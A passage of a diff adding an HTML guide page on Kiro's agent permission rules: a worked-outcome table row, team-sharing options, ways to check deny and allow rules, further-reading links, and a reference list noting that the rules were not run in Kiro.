+   <tr><td><code>sudo systemctl restart nginx</code></td><td data-h="Result">Blocked</td><td data-h="Because"><code>deny</code> on <code>"sudo *"</code></td></tr>
+  </tbody>
+ </table>
+ <p class="cap">Outcomes worked from Kiro's documented rules; not run in Kiro <a class="ref" href="#ref-11">[11]</a>.</p>
+ <div class="callout"><b>Sharing with a team:</b> since workspace rules live outside the repository <a class="ref" href="#ref-1">[1]</a>, a team can't commit a shared <code>permissions.yaml</code>. Two documented options remain: commit an agent profile in <code>.kiro/agents/</code> whose <code>permissions</code> field carries the workspace rules <a class="ref" href="#ref-5">[5]</a>, which loads only once the workspace is trusted <a class="ref" href="#ref-1">[1]</a>, or have an admin ship the user file's <code>deny</code> and <code>ask</code> rules through managed settings, which can't contain <code>allow</code> <a class="ref" href="#ref-8">[8]</a>. Pair <code>fs_read</code> denies with <code>.kiroignore</code> to keep secrets out of search results as well. Kiro checks search results against both <a class="ref" href="#ref-12">[12]</a>.</div>
+</div></section>
+
+<section class="band alt" id="checking"><div class="wrap">
+ <h2>Checking that a rule works</h2>
+ <p>Kiro's docs give a check for each kind of rule:</p>
+ <ul>
+  <li><b>An allow rule:</b> "run the same command again. A command that matches the saved rule no longer asks" <a class="ref" href="#ref-1">[1]</a>.</li>
+  <li><b>Presets:</b> <code>/permissions</code> → <b>Policies</b> shows <code>[active]</code> next to a preset in force <a class="ref" href="#ref-1">[1]</a>.</li>
+  <li><b>What tools exist:</b> <code>/tools</code> in CLI V3 lists the session's tools, including MCP tools <a class="ref" href="#ref-1">[1]</a>.</li>
+  <li><b>An admin rule:</b> trigger it, and check that the denial names the source "administration" <a class="ref" href="#ref-8">[8]</a>.</li>
+ </ul>
+ <p>For a <code>deny</code> rule, ask the agent to run a matching command, and also a variant you expect to slip past, such as a different flag order. The result tells you whether the rule needs a broader pattern or a hook. The docs we read don't say whether Kiro picks up edits to a hand-written <code>permissions.yaml</code> during a session, so start a new session after editing. <strong>Unverified.</strong></p>
+</div></section>
+
+<section class="band" id="learn-more"><div class="wrap">
+ <h2>Learn more</h2>
+ <ul class="links">
+  <li><a href="https://kiro.dev/docs/permissions/">Permissions (Kiro)</a><span>The full reference: capabilities, patterns, scopes, presets, workspace trust, Approve for me.</span></li>
+  <li><a href="https://kiro.dev/docs/cli/v3/permissions/">Permissions migration (Kiro CLI V3)</a><span>From 2.x <code>toolsSettings</code> to capability rules; glob-only patterns; <code>--trust-tools</code>.</span></li>
+  <li><a href="https://kiro.dev/docs/custom-agents/subagents/">Sub-agents (Kiro)</a><span>How parent and sub-agent policies combine.</span></li>
+  <li><a href="https://kiro.dev/docs/sandbox/">Local command sandbox (Kiro)</a><span>Network modes and <code>sandbox_network</code> host rules.</span></li>
+  <li><a href="https://kiro.dev/docs/enterprise/governance/permissions/">Permission policies (Kiro)</a><span><code>managed-settings.json</code> for admins.</span></li>
+  <li><a href="../securing-kiro-with-hooks/">Securing Kiro: guardrails with hooks</a><span>Part 7: when a glob isn't enough, a Pre Tool Use hook.</span></li>
+ </ul>
+</div></section>
+
+<section class="band alt" id="references"><div class="wrap">
+ <h2>References</h2>
+ <ol class="refs">
+  <li id="ref-1">Kiro, "Permissions": How it works (capabilities, meta-capabilities, effects, priority); Sandbox network rules; Defining rules (user and workspace files, <code>&lt;hash(workspaceRoot)&gt;</code>, stored outside the repository); Exclude syntax; Pattern matching; Shell command parsing; Scopes; Sub-agents; Policy presets (requested by a client, listed in a permissions file, available presets, choosing presets, presets in embedded and headless clients, trust invariants); Default behavior; Workspace trust; Managing permissions by surface (interactive approval flow, interactive tool management, approval scopes in CLI V3, CI and headless environments); Approve for me; Approval rule tiers. Read 6 December 2026. https://kiro.dev/docs/permissions/</li>
+  <li id="ref-2">Kiro, "Permissions migration" (CLI V3): Behavioral changes from 2.x (glob only, no regex; <code>?</code> not supported for shell or URL patterns; exclude-based deny); Session-scoped commands (<code>--trust-all-tools</code>, <code>--trust-tools</code>); CI and headless environments. Read 6 December 2026. https://kiro.dev/docs/cli/v3/permissions/</li>
+  <li id="ref-3">Kiro, "Capability-based permissions" (What's new in IDE 1.0): Overview; How it works. Read 6 December 2026. https://kiro.dev/docs/ide/whats-new-v1/permissions/</li>
+  <li id="ref-4">Kiro, "Local command sandbox": Network modes; Allow specific hosts (<code>sandbox_network</code> example, not part of <code>all</code>, sandboxed commands follow <code>fs_write</code> deny rules). Read 6 December 2026. https://kiro.dev/docs/sandbox/</li>
+  <li id="ref-5">Kiro, "Agent configuration reference": Permissions field; Upgrading from older configs. Read 6 December 2026. https://kiro.dev/docs/custom-agents/configuration-reference/</li>
+  <li id="ref-6">Kiro, "Sub-agents": Sub-agent permissions (CLI 2.x vs V3 table, stricter-result rules, <code>data-analyst</code> example, Upgrading trustedAgents). Read 6 December 2026. https://kiro.dev/docs/custom-agents/subagents/</li>
+  <li id="ref-7">Kiro, "Headless mode": tool approval in non-interactive runs (<code>--trust-tools</code>, <code>--trust-all-tools</code>, the <code>[denied]</code> message); best practices ("prefer <code>--trust-tools</code>"). Read 6 December 2026. https://kiro.dev/docs/cli/headless/</li>
+  <li id="ref-8">Kiro, "Permission policies": How it works; Deploy a permission policy; Rule format; Examples (allowlist via <code>exclude</code>, fall-through to user permissions); Validation and error handling; Verifying the policy. Read 6 December 2026. https://kiro.dev/docs/enterprise/governance/permissions/</li>
+  <li id="ref-9">Kiro, "Kiro Governance Language (KGL) reference": How rules combine (ungoverned tools, default deny, protected-path defaults). Read 6 December 2026. https://kiro.dev/docs/enterprise/enterprise-management/kgl/</li>
+  <li id="ref-10">Kiro, "Built-in tools": tool list; Shell tools respect <code>shell</code> capability rules. Read 6 December 2026. https://kiro.dev/docs/tools/</li>
+  <li id="ref-11">What we checked. Kiro is not installed on the writing machine, so no rule on this page was run in Kiro. Every claim comes from the pages listed here, downloaded on 6 December 2026 as Markdown (<code>https://kiro.dev/docs/&lt;page&gt;.md</code>). The Markdown export drops inline code that contains braces; we recovered <code>{a,b}</code> brace expansion and the <code>{ capability: shell, exclude: [...], effect: deny }</code> rule from the HTML pages. The worked-example outcomes, the two recommended sets and their outcome tables, and the <code>rm -fr</code> case are our reading of the documented glob rules. Not checked: how <code>&lt;hash&gt;</code> is computed; whether shell patterns are case-sensitive; whether a <code>filesystem</code> deny covers reads by unsandboxed shell commands; which hosts <code>COMMON_DEPENDENCIES</code> includes; which folder relative path patterns resolve against; whether edited files reload mid-session; whether presets other than <code>approve-for-me</code> work under <code>policies:</code>; <code>match</code> targets for <code>skill</code>, <code>power</code>, <code>context</code> and <code>diagnostics</code>. </li>
+  <li id="ref-12">Kiro, "Kiroignore": overview ("Before returning file or text search results, Kiro checks each result against your read permissions and ignore rules"). Read 6 December 2026. https://kiro.dev/docs/kiroignore/</li>
+ </ol>
+</div></section>
+
+<footer class="band"><div class="wrap">
+ <p>Sources: <a href="https://kiro.dev/docs/permissions/">Kiro permissions</a> · <a href="https://kiro.dev/docs/cli/v3/permissions/">Kiro CLI V3 permissions migration</a> · <a href="https://kiro.dev/docs/custom-agents/subagents/">Kiro sub-agents</a> · <a href="https://kiro.dev/docs/enterprise/governance/permissions/">Kiro permission policies</a> · docs only, Kiro not run · full list in <a href="#references">References</a>.</p>
+</div></footer>
+
+<script src="https://cdnjs.cloudflare.com/ajax/libs/mermaid/10.9.1/mermaid.min.js"></script>
+<script>
+{
+  const flash = (b, t, back) => { b.textContent = t; setTimeout(() => { b.textContent = back; }, 1600); };
+  const src = {};
+  document.querySelectorAll('pre.mermaid').forEach(p => { src[p.id] = p.textContent; });
+  document.querySelectorAll('[data-copy]').forEach(b => b.addEventListener('click', async () => {
+    try { await navigator.clipboard.writeText(src[b.dataset.copy] || ''); flash(b, 'Copied', 'Copy Mermaid'); }
+    catch (e) { flash(b, 'Copy failed', 'Copy Mermaid'); }
+  }));
+  document.querySelectorAll('.sh button').forEach(b => b.addEventListener('click', async () => {
+    const text = b.previousElementSibling.textContent.trim();
+    try { await navigator.clipboard.writeText(text); flash(b, 'Copied', 'Copy'); }
+    catch (e) { flash(b, 'Copy failed', 'Copy'); }
+  }));
+  if (window.mermaid) {
+    const t = document.documentElement.dataset.theme;
+    const dark = t ? t === 'dark' : matchMedia('(prefers-color-scheme: dark)').matches;
+    mermaid.initialize({startOnLoad:false,securityLevel:'strict',theme:'base',fontFamily:'Inter, sans-serif',
+      themeVariables:dark?{background:'#102238',primaryColor:'#1d3a5c',primaryTextColor:'#e6eef7',primaryBorderColor:'#4fb3e8',lineColor:'#9fb3c8',edgeLabelBackground:'#102238',textColor:'#e6eef7',clusterBkg:'#0b1726',clusterBorder:'#4fb3e8',titleColor:'#e6eef7'}
+      :{background:'#f4f8fb',primaryColor:'#e3f3fc',primaryTextColor:'#10223a',primaryBorderColor:'#4fb3e8',lineColor:'#10223a',edgeLabelBackground:'#ffffff',textColor:'#10223a',clusterBkg:'#ffffff',clusterBorder:'#4fb3e8',titleColor:'#10223a'}});
+    mermaid.run({querySelector:'pre.mermaid'}).catch(e => console.log(e));
+  }
+}
+</script>
+</body>
+</html>
